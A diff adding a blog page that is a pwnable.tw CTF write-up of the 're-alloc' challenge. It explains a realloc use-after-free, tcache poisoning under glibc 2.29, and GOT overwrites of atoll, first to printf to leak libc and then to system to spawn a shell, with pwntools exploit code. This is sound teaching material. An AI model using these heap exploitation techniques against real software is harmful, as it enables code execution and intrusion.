@@ -1,0 +1,280 @@
+<!doctype html>
+<html lang="en" data-palette="malachite" data-f-ga4="G-ZMH6NLL7C7">
+<head>
+<meta charset="UTF-8" />
+	<meta name="viewport" content="width=device-width, initial-scale=1" /><script>try{var t=localStorage.getItem("facet-theme");if(/^(dark|light|auto)$/.test(t))document.documentElement.dataset.theme=t}catch(e){}</script>
+	<meta name="description" content="A pwnable.tw writeup: a realloc that frees but keeps the pointer, two poisoned tcache bins, and atoll turned into printf and then system, with a step-by-step memory trace." />
+	<meta name="author" content="Shengtuo Hu" />
+	<meta name="theme-color" content="#13161c" media="(prefers-color-scheme: dark)" />
+	<meta name="theme-color" content="#f5f7f9" media="(prefers-color-scheme: light)" />
+	<title>re-alloc - nu1lptr</title>
+	<link rel="canonical" href="https://shengtuo.me/blog/pwnable-tw/re-alloc/" /><link rel="icon" href="https://shengtuo.me/favicon.ico" sizes="32x32" />
+	<link rel="icon" href="https://shengtuo.me/favicon.svg" type="image/svg+xml" />
+	<link rel="apple-touch-icon" href="https://shengtuo.me/apple-touch-icon.png" />
+	<link rel="alternate" type="application/rss+xml" title="nu1lptr - RSS Feed" href="https://shengtuo.me/rss.xml" />
+	<link rel="alternate" type="application/atom+xml" title="nu1lptr - Atom Feed" href="https://shengtuo.me/atom.xml" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/facet.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/cast/cast-layered.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/icons.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/giallo.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/css/site.css" />
+
+	<meta property="og:site_name" content="nu1lptr" /><meta property="og:title" content="re-alloc" />
+	<meta property="og:url" content="https://shengtuo.me/blog/pwnable-tw/re-alloc/" />
+	<meta property="og:description" content="A pwnable.tw writeup: a realloc that frees but keeps the pointer, two poisoned tcache bins, and atoll turned into printf and then system, with a step-by-step memory trace." />
+	<meta property="og:image" content="https://shengtuo.me/cards/blog/pwnable-tw/re-alloc.png" />
+	<meta property="og:locale" content="en_US" />
+	<meta property="og:type" content="article" />
+	<meta property="article:published_time" content="2026-12-29T21:40:00-08:00" />
+	<meta property="article:author" content="Shengtuo Hu" />
+	<meta property="article:tag" content="pwnable.tw" />
+	<meta property="article:tag" content="Reverse Engineering" /><meta name="twitter:card" content="summary_large_image" />
+	<meta name="twitter:title" content="re-alloc" />
+	<meta name="twitter:description" content="A pwnable.tw writeup: a realloc that frees but keeps the pointer, two poisoned tcache bins, and atoll turned into printf and then system, with a step-by-step memory trace." />
+	<meta name="twitter:image" content="https://shengtuo.me/cards/blog/pwnable-tw/re-alloc.png" />
+	<meta name="twitter:site" content="@nu1lptr_ext" />
+	<meta name="twitter:creator" content="@nu1lptr_ext" /><script type="application/ld+json">
+{
+	"@context": "https://schema.org",
+	"@type": "BlogPosting",
+	"@id": "https://shengtuo.me/blog/pwnable-tw/re-alloc/#article",
+	"mainEntityOfPage": "https://shengtuo.me/blog/pwnable-tw/re-alloc/",
+	"url": "https://shengtuo.me/blog/pwnable-tw/re-alloc/",
+	"headline": "re-alloc",
+	"description": "A pwnable.tw writeup: a realloc that frees but keeps the pointer, two poisoned tcache bins, and atoll turned into printf and then system, with a step-by-step memory trace.",
+	"datePublished": "2026-12-29T21:40:00-08:00",
+	"dateModified": "2026-12-29T21:40:00-08:00",
+	"image": "https://shengtuo.me/cards/blog/pwnable-tw/re-alloc.png",
+	"keywords": ["pwnable.tw","Reverse Engineering"],
+	"inLanguage": "en",
+	"author": {
+		"@type": "Person",
+		"@id": "https://shengtuo.me/#person",
+		"name": "Shengtuo Hu",
+		"url": "https://shengtuo.me/"
+	},
+	"publisher": { "@id": "https://shengtuo.me/#person" }
+}
+</script>
+
+
+
+</head>
+<body>
+  <a class="f-visually-hidden" href="#main">Skip to content</a>
+  <nav class="f-nav f-nav--fixed" aria-label="Site">
+  <a class="f-nav__brand" href="https://shengtuo.me">nu1lptr</a>
+  <a href="https://shengtuo.me/blog/" aria-current="page">Blog</a>
+  <a href="https://shengtuo.me/projects/">Projects</a>
+  <a href="https://shengtuo.me/resume/">Resume</a>
+  <button class="f-btn f-btn--quiet site-search-open" type="button" aria-label="Search" title="Search (/)" hidden>
+    <svg class="site-search-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="10.5" cy="10.5" r="6.5"/><path d="m15.5 15.5 5 5"/></svg>
+  </button>
+  <button class="f-theme-toggle" type="button" data-f-theme-toggle>Auto</button>
+</nav>
+
+  
+<main id="main" class="f-reading f-page f-prose site-post" data-f-code-ln="true" data-f-code-wrap="true" data-f-code-frame="false">
+<header class="f-reading__title">
+  <p class="f-kicker"><a href="https://shengtuo.me/blog/">nu1lptr&#39;s Blog</a></p>
+  <h1>re-alloc</h1>
+  <p class="f-meta site-post-meta">
+    <time datetime="2026-12-29">Dec 29, 2026</time> · 6 min read · <a href="https://shengtuo.me/tags/pwnable-tw/">pwnable.tw</a> · <a href="https://shengtuo.me/tags/reverse-engineering/">Reverse Engineering</a> · <button class="f-btn f-btn--quiet site-share" type="button">Share</button><span class="site-share-status" role="status"></span>
+  </p>
+</header>
+
+  <ul>
+<li>Re-alloc (200 pts): <a rel="noopener external" target="_blank" href="https://pwnable.tw/challenge/#40">https://pwnable.tw/challenge/#40</a></li>
+<li>My exploit: <a rel="noopener external" target="_blank" href="https://github.com/h1994st/pwnable/blob/main/pwnable.tw/re-alloc/exploit.py">https://github.com/h1994st/pwnable/blob/main/pwnable.tw/re-alloc/exploit.py</a></li>
+</ul>
+<p><code>re-alloc</code> does all its heap operations with one function: <code>realloc</code>. The bug is that <code>realloc(ptr, 0)</code> frees the chunk, but the program treats the result as an error and keeps the pointer. In this writeup, we use this dangling pointer to poison two tcache bins, and both of them give us <code>atoll@got</code>. The first one turns <code>atoll</code> into <code>printf</code> to leak libc, and the second one turns it into <code>system</code>.</p>
+<h2 id="overview"><a class="zola-anchor" href="#overview" aria-label="Link to this section">#</a>
+Overview</h2>
+<p>The challenge gives us a 64-bit binary and its libc (glibc 2.29).</p>
+<table><thead><tr><th>Protection</th><th>Status</th><th>What it means here</th></tr></thead><tbody>
+<tr><td>RELRO</td><td>Partial</td><td>the GOT is writable</td></tr>
+<tr><td>Canary</td><td>Yes</td><td>not a problem, we do not touch the stack</td></tr>
+<tr><td>NX</td><td>Yes</td><td>no shellcode on the heap</td></tr>
+<tr><td>PIE</td><td>No</td><td>the GOT and the PLT are at fixed addresses</td></tr>
+</tbody></table>
+<p>The menu has three useful options, and each of them is a different use of <code>realloc</code>:</p>
+<table><thead><tr><th>Option</th><th>Function</th><th>Call</th><th>Same as</th></tr></thead><tbody>
+<tr><td>1. Alloc</td><td><code>allocate</code></td><td><code>realloc(NULL, size)</code></td><td><code>malloc(size)</code></td></tr>
+<tr><td>2. Realloc</td><td><code>reallocate</code></td><td><code>realloc(heap[idx], size)</code></td><td></td></tr>
+<tr><td>3. Free</td><td><code>rfree</code></td><td><code>realloc(heap[idx], 0)</code></td><td><code>free</code></td></tr>
+</tbody></table>
+<p>The pointers are in a global array, <code>heap</code>. There are some limits:</p>
+<ul>
+<li><code>heap</code> has only two slots, and <code>allocate</code> needs an empty one.</li>
+<li>The size is at most <code>0x78</code>, so every chunk is small enough for tcache.</li>
+<li>No option prints the data of a chunk, so there is no easy leak.</li>
+</ul>
+<h2 id="the-bug"><a class="zola-anchor" href="#the-bug" aria-label="Link to this section">#</a>
+The Bug</h2>
+<p><code>reallocate</code> also accepts 0 as the size:</p>
+<pre class="giallo z-code" data-lang="c" data-name="reallocate (decompiled)"><code data-lang="c" data-name="reallocate (decompiled)"><span class="giallo-l"><span class="z-2">printf</span><span class="z-3">(&quot;</span><span class="z-6">Size:</span><span class="z-3">&quot;);</span></span>
+<span class="giallo-l"><span>size </span><span class="z-3">=</span><span class="z-2"> read_long</span><span class="z-3">();</span></span>
+<span class="giallo-l"><span class="z-3 z-i">if</span><span class="z-3"> (</span><span>size </span><span class="z-3">&gt;</span><span class="z-10"> 0x78</span><span class="z-3">) {</span></span>
+<span class="giallo-l"><span class="z-2">  puts</span><span class="z-3">(&quot;</span><span class="z-6">Too large!</span><span class="z-3">&quot;);</span></span>
+<span class="giallo-l"><span class="z-3 z-i">  return</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-3">}</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>ptr </span><span class="z-3">=</span><span class="z-2"> realloc</span><span class="z-3">(</span><span>heap</span><span class="z-3">[</span><span>idx</span><span class="z-3">],</span><span> size</span><span class="z-3">);</span><span class="z-1 z-i">  // size 0: free, return NULL</span></span>
+<span class="giallo-l"><span class="z-3 z-i">if</span><span class="z-3"> (!</span><span>ptr</span><span class="z-3">) {</span></span>
+<span class="giallo-l"><span class="z-2">  puts</span><span class="z-3">(&quot;</span><span class="z-6">alloc error</span><span class="z-3">&quot;);</span></span>
+<span class="giallo-l"><span class="z-3 z-i">  return</span><span class="z-3">;</span><span class="z-1 z-i">                        // heap[idx] is not cleared!</span></span>
+<span class="giallo-l"><span class="z-3">}</span></span>
+<span class="giallo-l"><span>heap</span><span class="z-3">[</span><span>idx</span><span class="z-3">] =</span><span> ptr</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-2">printf</span><span class="z-3">(&quot;</span><span class="z-6">Data:</span><span class="z-3">&quot;);</span></span>
+<span class="giallo-l"><span class="z-2">read_input</span><span class="z-3">(</span><span>heap</span><span class="z-3">[</span><span>idx</span><span class="z-3">],</span><span> size</span><span class="z-3">);</span></span></code></pre>
+<p>With size 0, <code>realloc</code> frees the chunk and returns <code>NULL</code>. The program prints <code>alloc error</code> and returns before it updates <code>heap[idx]</code>. <code>rfree</code> makes the same call, but it clears the slot afterwards.</p>
+<p>So, after <code>realloc(0, 0)</code>, <code>heap[0]</code> points to a free chunk. If we call <code>reallocate</code> on the same index again, we can write to this chunk. This is a use-after-free.</p>
+<h2 id="the-target"><a class="zola-anchor" href="#the-target" aria-label="Link to this section">#</a>
+The Target</h2>
+<p>What do we want to overwrite? The program reads every index and size with <code>read_long</code>:</p>
+<pre class="giallo z-code" data-lang="c" data-name="read_long (decompiled)"><code data-lang="c" data-name="read_long (decompiled)"><span class="giallo-l"><span class="z-7">char</span><span> buf</span><span class="z-3">[</span><span class="z-10">16</span><span class="z-3">];</span></span>
+<span class="giallo-l"><span class="z-2">__read_chk</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span> buf</span><span class="z-3">,</span><span class="z-10"> 16</span><span class="z-3">,</span><span class="z-10"> 17</span><span class="z-3">);</span></span>
+<span class="giallo-l"><span class="z-3 z-i">return</span><span class="z-2"> atoll</span><span class="z-3">(</span><span>buf</span><span class="z-3">);</span></span></code></pre>
+<p><code>atoll</code> takes our input as its first argument. If we replace <code>atoll@got</code> with <code>system</code>, then <code>/bin/sh</code> as the index gives us a shell.</p>
+<p>However, we do not know the address of <code>system</code> yet, and the binary does not import it. Therefore, we need to write to <code>atoll@got</code> twice:</p>
+<ol>
+<li>Write <code>printf@plt</code>. <code>atoll(buf)</code> becomes <code>printf(buf)</code>, a format string bug that leaks libc.</li>
+<li>Write <code>system</code>. <code>atoll(buf)</code> becomes <code>system(buf)</code>.</li>
+</ol>
+<p>The first value has to be <code>printf@plt</code>, not <code>printf@got</code>. The PLT entry is code, which the program can jump to. The GOT entry is only data.</p>
+<h2 id="step-by-step"><a class="zola-anchor" href="#step-by-step" aria-label="Link to this section">#</a>
+Step by Step</h2>
+<p>Before going through the exploit, here is the whole process. Every value comes from one run, with ASLR off. Use the buttons, or the arrow keys after clicking one of them.</p>
+<figure class="f-figure f-figure--bare f-wide">
+<div class="f-trace" data-f-trace="trace.json" style="--f-trace-label: 9ch;--f-trace-value: 14.5ch;"><p>This step-by-step memory trace needs JavaScript.</p></div>
+<figcaption>The GOT, heap[], the tcache bins and the two chunks, one qword per row. h0 and h1 show where heap[0] and heap[1] point. The binary was loaded with the challenge's libc; the remote addresses are different, but the offsets are the same.</figcaption>
+</figure>
+<h2 id="poisoning-a-tcache-bin"><a class="zola-anchor" href="#poisoning-a-tcache-bin" aria-label="Link to this section">#</a>
+Poisoning a tcache Bin</h2>
+<p>A tcache bin is a singly linked list of free chunks with the same size. The list data is in the first 16 bytes of each chunk, exactly where the user data was. <code>key</code> is there to detect double frees:</p>
+<pre class="giallo z-code" data-lang="c"><code data-lang="c"><span class="giallo-l"><span class="z-10">typedef</span><span class="z-7"> struct</span><span> tcache_entry </span><span class="z-3">{</span></span>
+<span class="giallo-l"><span class="z-7">  struct</span><span class="z-9"> tcache_entry </span><span class="z-3">*</span><span class="z-9">next</span><span class="z-3">;</span><span class="z-1 z-i">            // +0x0</span></span>
+<span class="giallo-l"><span class="z-7">  struct</span><span class="z-9"> tcache_perthread_struct </span><span class="z-3">*</span><span class="z-9">key</span><span class="z-3">;</span><span class="z-1 z-i">  // +0x8</span></span>
+<span class="giallo-l"><span class="z-3">}</span><span> tcache_entry</span><span class="z-3">;</span></span></code></pre>
+<p>If we overwrite <code>next</code> of a free chunk, we control the address that a later <code>malloc</code> returns.</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">alloc</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">20</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">A</span><span class="z-3">&quot; *</span><span class="z-7"> 0x</span><span class="z-10">20</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">realloc</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span class="z-10"> 0</span><span class="z-3">)</span><span class="z-1 z-i">                                 # free</span></span>
+<span class="giallo-l"><span class="z-2">realloc</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">30</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-2">p64</span><span class="z-3">(</span><span class="z-2">exe</span><span class="z-3">.</span><span class="z-9">got</span><span class="z-3">[&quot;</span><span class="z-6">atoll</span><span class="z-3">&quot;]))</span><span class="z-1 z-i">  # overwrite next</span></span>
+<span class="giallo-l"><span class="z-2">alloc</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">20</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">B</span><span class="z-3">&quot; *</span><span class="z-7"> 0x</span><span class="z-10">20</span><span class="z-3">)</span><span class="z-1 z-i">              # reuse the chunk</span></span></code></pre>
+<p>I call this chunk "Chunk A". After the third line, the <code>[0x30]</code> bin is <code>Chunk A -&gt; atoll@got</code>. After the fourth line, only <code>atoll@got</code> is left, and the next <code>malloc(0x20)</code> returns it.</p>
+<p>Note that, the third line also makes the chunk larger. Chunk A is next to the top chunk, so <code>realloc</code> expands it in place, and the size field changes from <code>0x30</code> to <code>0x40</code>. This does not matter for the fourth line: <code>malloc</code> selects the bin from the requested size, and never checks the size field of the chunk.</p>
+<h2 id="emptying-the-slots"><a class="zola-anchor" href="#emptying-the-slots" aria-label="Link to this section">#</a>
+Emptying the Slots</h2>
+<p>The bin is ready, but <code>heap[0]</code> and <code>heap[1]</code> both point to Chunk A. To call <code>allocate</code> again, we need an empty slot, so we have to free the same chunk twice. If we do this directly, glibc 2.29 aborts:</p>
+<pre class="giallo z-code" data-lang="plain"><code data-lang="plain"><span class="giallo-l"><span>free(): double free detected in tcache 2</span></span></code></pre>
+<p>When <code>free</code> finds the tcache address in <code>key</code>, it searches the bin for the chunk. The bin is selected from the size field. So, we expand the chunk again between the two frees:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">rfree</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">)</span><span class="z-1 z-i">                            # goes into [0x40]</span></span>
+<span class="giallo-l"><span class="z-2">realloc</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">40</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">C</span><span class="z-3">&quot; *</span><span class="z-7"> 0x</span><span class="z-10">40</span><span class="z-3">)</span><span class="z-1 z-i">  # size is now 0x50</span></span>
+<span class="giallo-l"><span class="z-2">rfree</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span><span class="z-1 z-i">                            # goes into [0x50]</span></span></code></pre>
+<p>This avoids the check in two ways: the data overwrites <code>key</code>, and the new size selects another bin. Both slots are now empty, and the <code>[0x30]</code> bin still has <code>atoll@got</code>.</p>
+<h2 id="the-second-bin"><a class="zola-anchor" href="#the-second-bin" aria-label="Link to this section">#</a>
+The Second Bin</h2>
+<p>One bin gives us <code>atoll@got</code> only once, but we need two writes. Therefore, we do the same thing with a new chunk, "Chunk B", in the <code>[0x20]</code> bin:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">alloc</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">10</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">D</span><span class="z-3">&quot; *</span><span class="z-7"> 0x</span><span class="z-10">10</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">realloc</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span class="z-10"> 0</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">realloc</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">50</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-2">p64</span><span class="z-3">(</span><span class="z-2">exe</span><span class="z-3">.</span><span class="z-9">got</span><span class="z-3">[&quot;</span><span class="z-6">atoll</span><span class="z-3">&quot;]))</span></span>
+<span class="giallo-l"><span class="z-2">alloc</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">10</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">E</span><span class="z-3">&quot; *</span><span class="z-7"> 0x</span><span class="z-10">10</span><span class="z-3">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-2">rfree</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">)</span><span class="z-1 z-i">                              # goes into [0x60]</span></span>
+<span class="giallo-l"><span class="z-2">realloc</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">60</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">F</span><span class="z-3">&quot; *</span><span class="z-7"> 0x</span><span class="z-10">60</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">rfree</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span><span class="z-1 z-i">                              # goes into [0x70]</span></span></code></pre>
+<p>The sizes are different this time, so Chunk B goes into bins that Chunk A has not used. I do this before the first GOT write, while <code>atoll</code> still works as usual.</p>
+<blockquote class="markdown-alert-note">
+<p>This works because of glibc 2.29. Only one real chunk was in each poisoned bin, so the count of the bin is already 0 when <code>atoll@got</code> is at its head. glibc 2.29 only checks that the bin is not <code>NULL</code>, but glibc 2.30 checks <code>tcache-&gt;counts[tc_idx] &gt; 0</code> and would not return our fake chunk.</p>
+</blockquote>
+<h2 id="leaking-libc"><a class="zola-anchor" href="#leaking-libc" aria-label="Link to this section">#</a>
+Leaking libc</h2>
+<p>The first write uses the <code>[0x30]</code> bin:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-2">alloc</span><span class="z-3">(</span><span class="z-10">0</span><span class="z-3">,</span><span class="z-7"> 0x</span><span class="z-10">20</span><span class="z-3">,</span><span class=" z-i"> data</span><span class="z-3">=</span><span class="z-2">p64</span><span class="z-3">(</span><span class="z-2">exe</span><span class="z-3">.</span><span class="z-9">plt</span><span class="z-3">[&quot;</span><span class="z-6">printf</span><span class="z-3">&quot;]))</span></span></code></pre>
+<p>Now, the index is a format string. On x86-64, <code>printf</code> takes the first six arguments from registers, and <code>rdi</code> is the format string itself. So, <code>%1$p</code> to <code>%5$p</code> are <code>rsi</code>, <code>rdx</code>, <code>rcx</code>, <code>r8</code> and <code>r9</code>, and from <code>%6$p</code> on, the values come from the stack:</p>
+<pre class="giallo z-code" data-lang="plain"><code data-lang="plain"><span class="giallo-l"><span>%N$p = [rsp + 8 * (N - 6)]</span></span></code></pre>
+<p>To find a useful index, set a breakpoint at the call of <code>atoll</code> in <code>read_long</code> (<code>0x40129d</code>), and look for libc addresses on the stack. These are some of the values from my run:</p>
+<table><thead><tr><th>Index</th><th>Location</th><th>What it is</th></tr></thead><tbody>
+<tr><td>3</td><td><code>rcx</code></td><td><code>__read_chk+9</code> (libc)</td></tr>
+<tr><td>6</td><td><code>rbp-0x30</code></td><td><code>_IO_2_1_stdout_</code> (libc)</td></tr>
+<tr><td>8</td><td><code>rbp-0x20</code></td><td><code>buf</code>, our format string</td></tr>
+<tr><td>11</td><td><code>rbp-0x8</code></td><td>canary</td></tr>
+<tr><td>13</td><td><code>rbp+0x8</code></td><td>return address in <code>allocate</code></td></tr>
+<tr><td>23</td><td></td><td>return address of <code>main</code>, <code>__libc_start_main+235</code> (libc)</td></tr>
+</tbody></table>
+<p>I use <code>%6$p</code>. <code>read_long</code> never initializes <code>rbp-0x30</code>, so the slot still has a value from an earlier call. Here, it is the <code>stdout</code> pointer that <code>puts</code> left there when it printed the menu.</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendlineafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Your choice: </span><span class="z-3">&quot;,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">1</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendlineafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Index:</span><span class="z-3">&quot;,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">%6$p</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>leaked_stdout</span><span class="z-3"> =</span><span class="z-12"> int</span><span class="z-3">(</span><span class="z-2">io</span><span class="z-3">.</span><span class="z-2">recvline</span><span class="z-3">(),</span><span class="z-10"> 16</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-3">.</span><span class="z-9">address</span><span class="z-3"> =</span><span> leaked_stdout</span><span class="z-3"> -</span><span> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">_IO_2_1_stdout_</span><span class="z-3">&quot;]</span></span></code></pre>
+<p><code>printf</code> returns the number of characters it printed: 14 for the address and 1 for the newline. 15 is not a valid index, so the program prints <code>Invalid !</code> and goes back to the menu.</p>
+<h2 id="getting-a-shell"><a class="zola-anchor" href="#getting-a-shell" aria-label="Link to this section">#</a>
+Getting a Shell</h2>
+<p>The second write uses the <code>[0x20]</code> bin. We need index 1 and size 16, but <code>atoll</code> is now <code>printf</code>, so <code>read_long</code> returns the number of printed characters. In other words, we have to print 1 character for the index and 16 characters for the size:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendlineafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Your choice: </span><span class="z-3">&quot;,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">1</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Index:</span><span class="z-3">&quot;,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">a</span><span>\x00</span><span class="z-3">&quot;)</span><span class="z-1 z-i">       # printf returns 1</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Size:</span><span class="z-3">&quot;,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-10">%16c</span><span>\x00</span><span class="z-3">&quot;)</span><span class="z-1 z-i">     # printf returns 16</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Data:</span><span class="z-3">&quot;,</span><span class="z-2"> p64</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">system</span><span class="z-3">&quot;]))</span></span></code></pre>
+<p><code>%16c</code> is better than 16 letters. <code>read_long</code> reads at most 16 bytes, so with 16 letters and a zero byte, the zero byte is left in the input. Then, <code>read_input</code> takes it as the data, <code>atoll@got</code> gets a wrong value, and the program crashes.</p>
+<p>The menu choice is read with <code>scanf</code>, not <code>read_long</code>, so the menu still works. We select "Free" and send the command as the index:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendlineafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Your choice: </span><span class="z-3">&quot;,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">3</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendlineafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">Index:</span><span class="z-3">&quot;,</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">/bin/sh</span><span>\x00</span><span class="z-3">&quot;)</span></span></code></pre>
+<p><code>atoll(buf)</code> is now <code>system("/bin/sh")</code>, and we get a shell.</p>
+<h2 id="references"><a class="zola-anchor" href="#references" aria-label="Link to this section">#</a>
+References</h2>
+<ul>
+<li><a rel="noopener external" target="_blank" href="https://hackmd.io/@dennisliuu-github/HJ_Pmt9Wo#Re-alloc">Dennis Liu's writeup of re-alloc</a></li>
+<li><a rel="noopener external" target="_blank" href="https://ctf-wiki.org/pwn/linux/user-mode/heap/ptmalloc2/implementation/tcache/">CTF Wiki: tcache</a></li>
+</ul>
+
+  
+<nav class="site-prev-next" aria-label="More posts"><a href="https://shengtuo.me/blog/http3-illustrated/">← Older: HTTP/3, Illustrated</a><a href="https://shengtuo.me/blog/pwnable-tw/tcache-tear/">Newer: tcache_tear →</a>
+</nav>
+
+<section class="site-comments" aria-labelledby="comments-title">
+  <h2 id="comments-title">Comments</h2>
+  <div class="giscus" id="comments"
+    data-repo="h1994st/h1994st.github.io" data-repo-id="MDEwOlJlcG9zaXRvcnk1NDYyMzcwMw=="
+    data-category="Announcements" data-category-id="DIC_kwDOA0F9184DOYmm"
+    data-mapping="specific" data-term="blog/pwnable-tw/re-alloc/" data-strict="1"
+    data-input-position="top" data-lang="en"
+    data-theme-dark="https://shengtuo.me/css/giscus/dark.css"
+    data-theme-light="https://shengtuo.me/css/giscus/light.css">
+    <p>Comments live in <a href="https://github.com/h1994st/h1994st.github.io/discussions">GitHub Discussions</a>.</p>
+  </div>
+</section>
+<script type="module" src="https://shengtuo.me/js/site/comments.js"></script>
+
+
+</main>
+
+  <footer class="f-footer"><div class="f-footer__cats" aria-hidden="true"></div>
+  <ul class="f-social site-footer-social" aria-label="Elsewhere">
+    <li><a class="f-social__link" href="https://github.com/h1994st" rel="me noopener"><span class="f-icon f-icon--github" aria-hidden="true"></span><span class="f-visually-hidden">GitHub</span></a></li>
+    <li><a class="f-social__link" href="https://scholar.google.com/citations?user=VOefXMMAAAAJ" rel="me noopener"><span class="f-icon f-icon--google-scholar" aria-hidden="true"></span><span class="f-visually-hidden">Google Scholar</span></a></li>
+    <li><a class="f-social__link" href="https://www.linkedin.com/in/shengtuo/" rel="me noopener"><span class="f-icon f-icon--linkedin" aria-hidden="true"></span><span class="f-visually-hidden">LinkedIn</span></a></li>
+    <li><a class="f-social__link" href="https://x.com/nu1lptr_ext" rel="me noopener"><span class="f-icon f-icon--x" aria-hidden="true"></span><span class="f-visually-hidden">X</span></a></li>
+    <li><a class="f-social__link" href="https://www.instagram.com/hst_nullderef/" rel="me noopener"><span class="f-icon f-icon--instagram" aria-hidden="true"></span><span class="f-visually-hidden">Instagram</span></a></li>
+  </ul>
+  <p class="site-footer-links"><a href="https://shengtuo.me/blog/">Blog</a> · <a href="https://shengtuo.me/notebook/">Notebook</a> · <a href="https://shengtuo.me/misc/">Misc.</a> · 
+    <a href="https://shengtuo.me/atom.xml">Feed</a>
+  </p>
+  <p>© 2027 Shengtuo Hu</p>
+</footer>
+
+  <dialog class="f-sheet" id="site-search" aria-label="Search" data-index="https://shengtuo.me/search_index.en.json">
